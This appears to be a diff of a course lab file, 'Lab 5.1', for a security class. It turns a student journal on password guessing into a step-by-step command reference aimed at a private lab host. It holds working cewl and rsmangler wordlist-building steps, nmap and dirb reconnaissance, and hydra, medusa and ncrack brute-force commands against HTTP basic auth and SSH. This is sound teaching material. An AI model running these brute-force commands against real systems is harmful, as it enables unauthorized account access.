@@ -1,265 +1,279 @@
-# Lab 5.1 - Password Guessing and Cracking
+# Lab 5.1 - Password Guessing Commands Reference
 
-## Overview
-This journal documents techniques and tools used for password guessing attacks against web authentication and SSH services in a controlled lab environment.
-
-**Target:** 10.0.5.21  
-**Date:** September 29, 2025
+## Target Information
+- **Target IP:** 10.0.5.21
+- **DNS Server:** shire (10.0.5.22)
 
 ---
 
-## CEWL - Custom Wordlist Generator
-
-### Purpose
-CEWL (Custom Word List generator) crawls websites to create targeted wordlists based on content found on specific pages.
-
-### Commands Used
+## Deliverable 1: NSLookup
 
 ```bash
-# Basic syntax
-cewl http://10.0.5.21/bios/frodo.html -d 2 -m 5 -w frodo_raw.txt
-cewl http://10.0.5.21/bios/pippin.html -d 2 -m 5 -w pippin_raw.txt
-cewl http://10.0.5.21/bios/bilbo.html -d 2 -m 5 -w bilbo_raw.txt
-cewl http://10.0.5.21/bios/samwise.html -d 2 -m 5 -w samwise_raw.txt
+nslookup 10.0.5.21 10.0.5.22
 ```
 
-### Key Parameters
-- `-d <depth>` - Crawl depth (how many links deep to follow)
-- `-m <length>` - Minimum word length to capture
-- `-w <file>` - Output file for wordlist
-- `--with-numbers` - Include words with numbers (optional)
-
-### Best Practices
-- Focus on **proper nouns** from biographical pages
-- Use full page URLs, not shortened versions
-- Target depth of 1-2 to avoid gathering too much irrelevant content
-- Minimum word length of 5+ characters helps filter common words
-
-### Post-Processing
-After generating raw wordlists:
-1. Review and manually edit files
-2. Remove common words (the, and, is, from, etc.)
-3. Keep 4-5 most unique/interesting proper nouns per target
-4. Focus on names, places, and significant terms from bios
-
 ---
 
-## rsmangler - Wordlist Mangling
+## Building Wordlists
 
-### Purpose
-rsmangler takes wordlists and creates variations by adding numbers, special characters, mixed case, leet speak, and other common password patterns.
-
-### Commands Used
+### Step 1: Use CEWL to Create Initial Wordlists
 
 ```bash
-rsmangler --file frodo_raw.txt --output frodo_mangled.txt --min 9 --max 12
-rsmangler --file pippin_raw.txt --output pippin_mangled.txt --min 9 --max 12
-rsmangler --file bilbo_raw.txt --output bilbo_mangled.txt --min 9 --max 12
-rsmangler --file samwise_raw.txt --output samwise_mangled.txt --min 9 --max 12
+# Create wordlists for each character
+cewl http://10.0.5.21/bios/frodo -d 2 -m 5 -w frodo_wordlist.txt
+cewl http://10.0.5.21/bios/pippin -d 2 -m 5 -w pippin_wordlist.txt
+cewl http://10.0.5.21/bios/bilbo -d 2 -m 5 -w bilbo_wordlist.txt
+cewl http://10.0.5.21/bios/samwise -d 2 -m 5 -w samwise_wordlist.txt
 ```
 
-### Key Parameters
-- `--file <input>` - Source wordlist
-- `--output <output>` - Mangled output file
-- `--min <num>` - Minimum password length
-- `--max <num>` - Maximum password length
-- Various disable switches available (check man page)
+### Step 2: View and Clean Wordlists
 
-### Configuration
-- Password length: 9-12 characters (lab requirement)
-- Target wordlist size: Under 1,500 entries for efficiency
-- Check size with: `wc -l mangled.txt`
+```bash
+# View the wordlists
+cat frodo_wordlist.txt
+cat pippin_wordlist.txt
+cat bilbo_wordlist.txt
+cat samwise_wordlist.txt
 
-### Important Notes
-⚠️ **CRITICAL:** Source wordlist file MUST have a newline at the end
-- Open file in nano and verify blank line after last word
-- rsmangler may fail or produce incomplete output without this
+# Count words in each list
+wc -l *_wordlist.txt
+```
 
-### Mangling Techniques Applied
-- Capitalization variations (First, CAPS, MiXeD)
-- Leet speak substitutions (a=4, e=3, i=1, o=0, s=5, t=7)
-- Appending years (2024, 2025, etc.)
-- Adding special characters (!@#$%^&*)
-- Number prefixes and suffixes
+### Step 3: Create Short Lists (4-5 unique proper nouns each)
+
+```bash
+# Create short lists with your best 4-5 words per character
+nano bilbo_short.txt
+nano frodo_short.txt
+nano pippin_short.txt
+nano samwise_short.txt
+```
+
+**Remember:** Add a blank line at the end of each short list file!
+
+### Step 4: Mangle Wordlists with rsmangler
+
+```bash
+# Mangle each short list (min 9, max 12 characters)
+rsmangler --file bilbo_short.txt --output bilbo_mangled.txt --min 9 --max 12
+rsmangler --file frodo_short.txt --output frodo_mangled.txt --min 9 --max 12
+rsmangler --file pippin_short.txt --output pippin_mangled.txt --min 9 --max 12
+rsmangler --file samwise_short.txt --output samwise_mangled.txt --min 9 --max 12
+
+# Check the size of mangled lists (should be under 1,500 lines each)
+wc -l *_mangled.txt
+```
 
 ---
 
-## Password Cracking Tools
-
-### Hydra (Primary Tool Used)
-
-#### HTTP Basic Authentication
+## Deliverable 2: Service Scan
 
 ```bash
-# Basic syntax
-hydra -l <username> -P <password_file> <target> http-get /<directory>/
+# Scan for listening TCP services with version detection
+nmap -sV 10.0.5.21
+```
 
-# Example commands
+---
+
+## Deliverable 3: Directory Enumeration with dirb
+
+```bash
+# Run dirb with recursion turned off (-r flag)
+dirb http://10.0.5.21 -r
+```
+
+---
+
+## Deliverable 4: Access Protected Directory
+
+```bash
+# Try to access the protected directory (replace /secret/ with actual path found)
+curl http://10.0.5.21/secret/
+
+# Or visit in browser:
+# http://10.0.5.21/secret/
+```
+
+---
+
+## Deliverable 5: HTTP Password Cracking (3 out of 4)
+
+**Usernames:** frodo, bilbo, pippin, samwise
+
+**CRITICAL:** Always end the directory path with a `/` to avoid false positives!
+
+```bash
+# Crack HTTP basic auth passwords for each user
 hydra -l frodo -P frodo_mangled.txt 10.0.5.21 http-get /secret/
 hydra -l bilbo -P bilbo_mangled.txt 10.0.5.21 http-get /secret/
-hydra -l samwise -P samwise_mangled.txt 10.0.5.21 http-get /secret/
 hydra -l pippin -P pippin_mangled.txt 10.0.5.21 http-get /secret/
+hydra -l samwise -P samwise_mangled.txt 10.0.5.21 http-get /secret/
 ```
 
-**⚠️ CRITICAL ISSUE:** Hydra produces false positives if you omit the trailing `/` on protected directories!
-- ❌ Wrong: `http-get /secret`
-- ✅ Correct: `http-get /secret/`
-
-**Always validate successful credentials in a browser!**
-
-#### SSH Authentication
+### Verify in Browser
 
 ```bash
-# Basic syntax
-hydra -l <username> -P <password_file> ssh://<target>
-
-# Example commands
-hydra -l frodo.baggins -P frodo_mangled.txt ssh://10.0.5.21 -t 4
-hydra -l bilbo.baggins -P bilbo_mangled.txt ssh://10.0.5.21 -t 4
-hydra -l samwise.gamgee -P samwise_mangled.txt ssh://10.0.5.21 -t 4
+# Test each discovered password in browser:
+# http://10.0.5.21/secret/
 ```
 
-**Note:** SSH usernames use `first.lastname` format, NOT just first names
+---
 
-#### Useful Hydra Flags
-- `-l <user>` - Single username
-- `-L <file>` - Username list
-- `-p <pass>` - Single password
-- `-P <file>` - Password list
-- `-t <num>` - Number of parallel tasks (default 16)
-- `-v` - Verbose mode
-- `-V` - Show login attempts
-- `-f` - Exit after first valid credential found
+## Deliverable 6: SSH Password Cracking (3 out of 4)
 
-#### SSH-Specific Considerations
-- SSH is MUCH slower than HTTP authentication
-- SSH servers often limit parallel connections
-- Use `-t 4` to limit parallel tasks and avoid connection issues
-- Expect ~150 tries/minute vs thousands for HTTP
-- SSH may tear down sessions after failed attempts
+**SSH Usernames (format: first.lastname):**
+- frodo.baggins
+- bilbo.baggins
+- samwise.gamgee
+- peregrin.took (NOT pippin - that's a nickname!)
 
-### Alternative Tools (Not Used in This Lab)
-
-#### Medusa
 ```bash
-# Syntax
-medusa -h <host> -u <user> -P <passfile> -M <module>
+# Crack SSH passwords for each user
+hydra -l frodo.baggins -P frodo_mangled.txt ssh://10.0.5.21
+hydra -l bilbo.baggins -P bilbo_mangled.txt ssh://10.0.5.21
+hydra -l samwise.gamgee -P samwise_mangled.txt ssh://10.0.5.21
+hydra -l peregrin.took -P pippin_mangled.txt ssh://10.0.5.21
+```
 
-# Example
-medusa -h 10.0.5.21 -u frodo -P frodo_mangled.txt -M http
+### Test SSH Login
+
+```bash
+# Test discovered credentials
+ssh frodo.baggins@10.0.5.21
+ssh bilbo.baggins@10.0.5.21
+ssh samwise.gamgee@10.0.5.21
+ssh peregrin.took@10.0.5.21
+```
+
+---
+
+## Alternative Tools (Optional)
+
+### Using Medusa Instead of Hydra
+
+```bash
+# HTTP basic auth
+medusa -h 10.0.5.21 -u frodo -P frodo_mangled.txt -M http -m DIR:/secret/
+
+# SSH
 medusa -h 10.0.5.21 -u frodo.baggins -P frodo_mangled.txt -M ssh
 ```
 
-#### ncrack
-```bash
-# Syntax
-ncrack -u <user> -P <passfile> <host>:<port>
+### Using ncrack Instead of Hydra
 
-# Example
-ncrack -u frodo -P frodo_mangled.txt 10.0.5.21:80
-ncrack -u frodo.baggins -P frodo_mangled.txt 10.0.5.21:22
+```bash
+# HTTP basic auth
+ncrack -u frodo -P frodo_mangled.txt http://10.0.5.21/secret/
+
+# SSH
+ncrack -u frodo.baggins -P frodo_mangled.txt ssh://10.0.5.21
 ```
 
 ---
 
-## Issues Encountered and Resolutions
+## Useful Commands
 
-### Issue 1: DNS Lookup Failures
-**Problem:** Initial nslookup commands returned "Non-existent domain"
+### File Management
 
-**Cause:** Not querying the correct DNS server (shire DNS)
-
-**Resolution:** 
 ```bash
-# Specify shire DNS server explicitly
-nslookup 10.0.5.21 10.0.5.1
-# or
-nslookup 10.0.5.21 10.0.5.2
+# Create directory
+mkdir wordlists
+
+# Move files
+mv *_wordlist.txt wordlists/
+
+# Copy files
+cp -r wordlists/ ~/SEC-335-215/
+
+# View file contents
+cat filename.txt
+head -20 filename.txt
+tail -20 filename.txt
+
+# Count lines in file
+wc -l filename.txt
 ```
 
-### Issue 2: Hydra False Positives (HTTP)
-**Problem:** Hydra reported successful password but browser authentication failed
+### Git Commands
 
-**Cause:** Missing trailing `/` on protected directory path
-
-**Resolution:**
-- Always include trailing slash: `http-get /secret/`
-- Validate ALL successful credentials manually in browser
-- Test URL format: `http://username:password@10.0.5.21/secret/`
-
-### Issue 3: SSH Connection Limits
-**Problem:** Hydra SSH attacks getting connection refused or very slow
-
-**Cause:** Too many parallel connections overwhelming SSH service
-
-**Resolution:**
 ```bash
-# Limit parallel tasks to 4
-hydra -l user.name -P wordlist.txt ssh://10.0.5.21 -t 4
+# Navigate to repo
+cd ~/SEC-335-215
+
+# Add files
+git add .
+
+# Commit changes
+git commit -m "Your commit message"
+
+# Push to GitHub
+git push origin main
+
+# Pull changes
+git pull origin main
 ```
 
-### Issue 4: rsmangler Not Working
-**Problem:** rsmangler producing errors or incomplete output
+---
 
-**Cause:** Source wordlist missing newline at end of file
+## Tips and Notes
 
-**Resolution:**
-- Open file in nano
-- Ensure blank line exists after last word
-- Save and re-run rsmangler
-
-### Issue 5: Wordlist Too Large
-**Problem:** Password cracking taking extremely long
-
-**Cause:** Mangled wordlists exceeding 1,500 entries
-
-**Resolution:**
-- Start with only 4-5 best words from CEWL output
-- Manually curate source lists before mangling
-- Check size: `wc -l wordlist.txt`
-- Remove unlikely candidates
+1. **CEWL Issues:** If cewl returns few words, adjust the `-d` (depth) flag
+2. **Rsmangler:** Make sure short list files have a blank line at the end
+3. **Hydra False Positives:** Always end HTTP directory paths with `/`
+4. **Verify Passwords:** Test all discovered passwords in a browser or SSH client
+5. **SSH Username Format:** Use `first.lastname` not just first name
+6. **Pippin's SSH:** Username is `peregrin.took` (his real name, not nickname)
 
 ---
 
-## Discovered Credentials
+## Recommended Word Selection (Proper Nouns)
 
-### HTTP Authentication (username format: firstname)
+### Bilbo
+- Belladonna (mother)
+- Bungo (father)
+- Baggins (family)
+- Hobbiton (home)
+- Sting (sword)
 
-| Username | Password | Status |
-|----------|----------|--------|
-| frodo    | [REDACTED] | ✓ Verified |
-| bilbo    | [REDACTED] | ✓ Verified |
-| samwise  | [REDACTED] | ✓ Verified |
-| pippin   | [REDACTED] | ✓ Verified |
+### Frodo
+- Drogo (father)
+- Primula (mother)
+- Brandybuck (family)
+- Strider (friend)
+- Burden (ring theme)
 
-### SSH Authentication (username format: first.lastname)
+### Pippin
+- Paladin (father)
+- Eglantine (mother)
+- Tuckborough (home)
+- Faramir (friend)
+- Diamond (spouse)
 
-| Username        | Password | Status |
-|-----------------|----------|--------|
-| frodo.baggins   | [REDACTED] | ✓ Verified |
-| bilbo.baggins   | [REDACTED] | ✓ Verified |
-| samwise.gamgee  | [REDACTED] | ✓ Verified |
+### Samwise
+- Hamfast (father)
+- Rosie (spouse)
+- Gamgee (family)
+- Gardener (profession)
+- Elanor (daughter)
 
-**Note:** Pippin SSH account not tested (nickname, not proper first name)
+---
+
+## Deliverable 7: Journal Entry
+
+Create a wiki page documenting:
+- Notes on using CEWL
+- Notes on using rsmangler with parameters
+- Any issues encountered and how they were resolved
+- Notes on hydra/medusa/ncrack usage
+- Successfully cracked credentials (save for later use!)
 
 ---
 
-## Key Takeaways
+## Deliverable 8: Reflection Questions
 
-### What Worked Well
-1. **Targeted wordlists** - CEWL scraped biographical content produced highly relevant password candidates
-2. **Proper noun focus** - Names, places, and significant terms from bios were most successful
-3. **Systematic approach** - One target at a time, verify each success before moving on
-4. **Tool selection** - Hydra provided good balance of speed and reliability
-
-### Lessons Learned
-1. **Always validate** - Don't trust tool output alone, manually verify all credentials
-2. **Read the warnings** - Hydra's false positive warning about trailing `/` is critical
-3. **Patience with SSH** - SSH brute forcing is inherently slower, adjust expectations
-4. **Quality over quantity** - Smaller, well-curated wordlists outperform large generic ones
-5. **Documentation matters** - These credentials will be needed later in the course
-
----
-## Reflection
-1. My passwords are not guessable, surely someone could sit behind their computer and spam passwords but it would take a while if not forever, for them to actually guess mine.
-2. I can improve my password tradecraft by creating different passwords with unique characters and numbers. Additionally, capitalizing random points in the password can help protect against certain attacks.
+Answer these questions:
+1. Are your own passwords guessable?
+2. Are they repeated over multiple systems and services?
+3. Are they included in lists such as rockyou?
+4. How can you improve your password tradecraft?
+5. What are you doing right?
